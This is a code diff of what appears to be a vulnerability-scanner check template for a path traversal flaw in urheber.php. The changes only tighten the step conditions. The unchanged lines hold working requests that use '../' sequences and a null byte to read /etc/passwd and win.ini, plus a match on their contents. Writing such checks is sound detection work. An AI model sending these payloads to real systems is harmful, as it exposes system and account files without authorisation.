@@ -110,21 +110,21 @@ steps:
   - id: read-passwd
     action: tcp_connect
     port: "{{port}}"
-    condition: "res.ready && ctl.connected"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
     send: "GET {{dir}}/urheber.php?name=../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
     store_as: pw
 
   - id: read-ini
     action: tcp_connect
     port: "{{port}}"
-    condition: "res.ready && ctl.connected"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
     send: "GET {{dir}}/urheber.php?name=../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
     store_as: ini
 
   - id: check
     action: script
     store_as: res
-    condition: "res.ready && ctl.connected"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
     code: |
       let body = |r| { if type_of(r.banner) == "string" { r.banner } else { "" } };
       let hit = |r| { ereg("root:.*:0:0", body.call(r)) || stridx(body.call(r), "[fonts]") >= 0 };
